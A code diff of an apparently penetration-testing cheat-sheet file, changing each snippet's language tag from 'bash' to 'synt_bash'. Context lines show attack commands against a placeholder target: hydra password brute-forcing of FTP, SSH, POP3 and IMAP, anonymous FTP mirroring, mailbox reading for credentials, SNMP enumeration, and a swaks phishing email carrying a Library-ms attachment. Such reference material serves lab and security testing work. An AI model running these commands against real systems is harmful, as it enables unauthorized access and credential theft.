@@ -33,7 +33,7 @@ ftp {{RHOST}}
 wget -m ftp://anonymous:anonymous@{{RHOST}}
 wget -m --no-passive ftp://anonymous:anonymous@{{RHOST}}
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "FTP - Bruteforce (hydra)",
@@ -44,7 +44,7 @@ wget -m --no-passive ftp://anonymous:anonymous@{{RHOST}}
 # Note: -e nsr = empty password, password = username, reversed
 hydra -L users.txt -P /usr/share/wordlists/fasttrack.txt -e nsr {{RHOST}} ftp
 hydra -L <(tr A-Z a-z < users.txt) -P /usr/share/wordlists/fasttrack.txt -e nsr {{RHOST}} ftp`,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -74,7 +74,7 @@ msf> use scanner/ssh/ssh_enumusers`
 # Note: -e nsr = empty password, password = username, reversed
 hydra -L users.txt -P /usr/share/wordlists/fasttrack.txt -e nsr {{RHOST}} ssh
 hydra -L <(tr A-Z a-z < users.txt) -P /usr/share/wordlists/fasttrack.txt -e nsr {{RHOST}} ssh`,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -115,7 +115,7 @@ swaks --to RECIEVER@example.com --from SENDER@example.com --attach @config.Libra
 # 2. Same, authenticated (-ap prompts for the password)
 swaks --to RECIEVER@example.com --from SENDER@example.com -ap --attach @config.Library-ms --server {{RHOST}} --body "Please checkout this document" --header "Subject: Urgent Configuration Setup"
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -147,7 +147,7 @@ hydra -L <(tr A-Z a-z < users.txt) -P /usr/share/wordlists/fasttrack.txt -e snr 
 # 2. Bruteforce POP3S (SSL/TLS, port 995)
 hydra -L users.txt -P /usr/share/wordlists/fasttrack.txt -e snr {{RHOST}} pop3s
 hydra -L <(tr A-Z a-z < users.txt) -P /usr/share/wordlists/fasttrack.txt -e snr {{RHOST}} pop3s`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "POP3 - Read mailboxes",
@@ -175,7 +175,7 @@ RETR 1  # Retrieve first email
 RETR 2  # Second email
 
 QUIT`,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -243,13 +243,13 @@ hydra -L <(tr A-Z a-z < users.txt) -P /usr/share/wordlists/fasttrack.txt -e nsr 
 # 2. Bruteforce IMAPS (SSL/TLS, port 993)
 hydra -L users.txt -P /usr/share/wordlists/fasttrack.txt -e nsr {{RHOST}} imaps
 hydra -L <(tr A-Z a-z < users.txt) -P /usr/share/wordlists/fasttrack.txt -e nsr {{RHOST}} imaps`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "IMAP - Read mailboxes",
                 description: "Log in to IMAP with valid credentials and read the mails (look for credentials and internal info).",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "curl (IMAP / IMAPS)",
@@ -285,7 +285,7 @@ a5 LOGOUT`
                 title: "SNMP - Enumeration",
                 description: "Walk the SNMP tree with a (default) community string to dump users, processes, software and network info.",
                 code: ``,
-                code_language: bash,
+                code_language: synt_bash,
                 command_list: [
                     {
                         "description": "snmpwalk",
@@ -437,7 +437,7 @@ help
 ?
 ls
 info`,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
